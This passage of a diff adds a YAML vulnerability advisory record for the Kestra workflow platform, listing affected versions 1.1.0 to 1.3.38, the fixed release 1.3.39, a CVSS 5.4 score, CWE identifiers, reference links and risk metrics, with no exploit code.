+      - pkg:maven/io.kestra/kestra@1.1.0
+      - pkg:maven/io.kestra/kestra@1.1.1
+      - pkg:maven/io.kestra/kestra@1.1.2
+      - pkg:maven/io.kestra/kestra@1.1.3
+      - pkg:maven/io.kestra/kestra@1.1.4
+      - pkg:maven/io.kestra/kestra@1.1.5
+      - pkg:maven/io.kestra/kestra@1.1.6
+      - pkg:maven/io.kestra/kestra@1.1.7
+      - pkg:maven/io.kestra/kestra@1.1.8
+      - pkg:maven/io.kestra/kestra@1.1.9
+      - pkg:maven/io.kestra/kestra@1.1.10
+      - pkg:maven/io.kestra/kestra@1.1.11
+      - pkg:maven/io.kestra/kestra@1.1.12
+      - pkg:maven/io.kestra/kestra@1.1.13
+      - pkg:maven/io.kestra/kestra@1.1.14
+      - pkg:maven/io.kestra/kestra@1.1.15
+      - pkg:maven/io.kestra/kestra@1.1.18
+      - pkg:maven/io.kestra/kestra@1.1.20
+      - pkg:maven/io.kestra/kestra@1.2.0
+      - pkg:maven/io.kestra/kestra@1.2.1
+      - pkg:maven/io.kestra/kestra@1.2.2
+      - pkg:maven/io.kestra/kestra@1.2.3
+      - pkg:maven/io.kestra/kestra@1.2.4
+      - pkg:maven/io.kestra/kestra@1.2.5
+      - pkg:maven/io.kestra/kestra@1.2.6
+      - pkg:maven/io.kestra/kestra@1.2.7
+      - pkg:maven/io.kestra/kestra@1.2.8
+      - pkg:maven/io.kestra/kestra@1.2.9
+      - pkg:maven/io.kestra/kestra@1.2.10
+      - pkg:maven/io.kestra/kestra@1.2.11
+      - pkg:maven/io.kestra/kestra@1.2.12
+      - pkg:maven/io.kestra/kestra@1.2.13
+      - pkg:maven/io.kestra/kestra@1.2.14
+      - pkg:maven/io.kestra/kestra@1.2.15
+      - pkg:maven/io.kestra/kestra@1.2.16
+      - pkg:maven/io.kestra/kestra@1.2.17
+      - pkg:maven/io.kestra/kestra@1.2.18
+      - pkg:maven/io.kestra/kestra@1.2.19
+      - pkg:maven/io.kestra/kestra@1.2.21
+      - pkg:maven/io.kestra/kestra@1.2.22
+      - pkg:maven/io.kestra/kestra@1.2.23
+      - pkg:maven/io.kestra/kestra@1.2.24
+      - pkg:maven/io.kestra/kestra@1.3.0
+      - pkg:maven/io.kestra/kestra@1.3.1
+      - pkg:maven/io.kestra/kestra@1.3.2
+      - pkg:maven/io.kestra/kestra@1.3.3
+      - pkg:maven/io.kestra/kestra@1.3.4
+      - pkg:maven/io.kestra/kestra@1.3.5
+      - pkg:maven/io.kestra/kestra@1.3.6
+      - pkg:maven/io.kestra/kestra@1.3.7
+      - pkg:maven/io.kestra/kestra@1.3.8
+      - pkg:maven/io.kestra/kestra@1.3.9
+      - pkg:maven/io.kestra/kestra@1.3.10
+      - pkg:maven/io.kestra/kestra@1.3.11
+      - pkg:maven/io.kestra/kestra@1.3.12
+      - pkg:maven/io.kestra/kestra@1.3.13
+      - pkg:maven/io.kestra/kestra@1.3.14
+      - pkg:maven/io.kestra/kestra@1.3.15
+      - pkg:maven/io.kestra/kestra@1.3.16
+      - pkg:maven/io.kestra/kestra@1.3.17
+      - pkg:maven/io.kestra/kestra@1.3.18
+      - pkg:maven/io.kestra/kestra@1.3.19
+      - pkg:maven/io.kestra/kestra@1.3.20
+      - pkg:maven/io.kestra/kestra@1.3.21
+      - pkg:maven/io.kestra/kestra@1.3.22
+      - pkg:maven/io.kestra/kestra@1.3.23
+      - pkg:maven/io.kestra/kestra@1.3.24
+      - pkg:maven/io.kestra/kestra@1.3.25
+      - pkg:maven/io.kestra/kestra@1.3.26
+      - pkg:maven/io.kestra/kestra@1.3.27
+      - pkg:maven/io.kestra/kestra@1.3.28
+      - pkg:maven/io.kestra/kestra@1.3.29
+      - pkg:maven/io.kestra/kestra@1.3.30
+      - pkg:maven/io.kestra/kestra@1.3.31
+      - pkg:maven/io.kestra/kestra@1.3.32
+      - pkg:maven/io.kestra/kestra@1.3.33
+      - pkg:maven/io.kestra/kestra@1.3.34
+      - pkg:maven/io.kestra/kestra@1.3.35
+      - pkg:maven/io.kestra/kestra@1.3.36
+      - pkg:maven/io.kestra/kestra@1.3.37
+      - pkg:maven/io.kestra/kestra@1.3.38
+    fixed_packages:
+      - pkg:maven/io.kestra/kestra@1.3.39
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/kestra-io/kestra
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/kestra-io/kestra
+        commit: f3395da08783ec273d23bf69db96fce8c1f6665c
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '5.4'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:L/I:L/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-52wv-cgfg-4j6x/GHSA-52wv-cgfg-4j6x.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-284
+  - CWE-672
+references:
+  - url: https://github.com/kestra-io/kestra
+    reference_type:
+    reference_id:
+  - url: https://github.com/kestra-io/kestra/commit/f3395da08783ec273d23bf69db96fce8c1f6665c
+    reference_type:
+    reference_id:
+  - url: https://github.com/kestra-io/kestra/pull/19328
+    reference_type:
+    reference_id:
+  - url: https://github.com/kestra-io/kestra/releases/tag/v1.3.39
+    reference_type:
+    reference_id:
+  - url: https://github.com/kestra-io/kestra/security/advisories/GHSA-52wv-cgfg-4j6x
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/CVE-2026-123350
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-12-09 22:02:40+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '4.9'
+  risk_score: '2.5'
